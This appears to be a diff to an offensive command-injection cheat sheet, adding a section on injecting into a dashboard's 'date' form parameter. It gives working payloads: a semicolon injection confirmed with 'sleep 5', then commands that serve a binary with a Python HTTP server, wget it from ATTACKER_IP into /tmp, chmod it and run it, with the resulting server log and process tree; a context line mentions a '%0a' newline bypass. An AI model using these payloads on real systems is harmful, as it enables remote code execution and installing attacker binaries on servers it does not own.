@@ -441,6 +441,33 @@ encoding
 
 ---
 
+## Dashboard report parameter
+
+After reaching an administrative dashboard, inspect the request behind its action button. In the observed path, a `date` form parameter was appended to a shell command. A semicolon executed a second command; a timed `sleep` confirmed the injection before the operator fetched and ran a binary. The later process tree showed `/bin/sh -c bash report.sh ;/tmp/p.bin` under the web application's user.
+
+```text
+date=;sleep+5
+```
+
+```bash
+python3 -m http.server 8000
+```
+
+```text
+date=;wget+-O+/tmp/p.bin+http://ATTACKER_IP:8000/poseidon.bin
+date=;chmod+777+/tmp/p.bin
+date=;/tmp/p.bin
+```
+
+```text
+"GET /poseidon.bin HTTP/1.1" 200
+/bin/sh -c bash report.sh ;/tmp/p.bin
+```
+
+The `+` characters above represent spaces in the submitted form value. The successful request ran as the web application user.
+
+---
+
 ## Newline Bypass
 
 Often not blacklisted - use `%0a`:
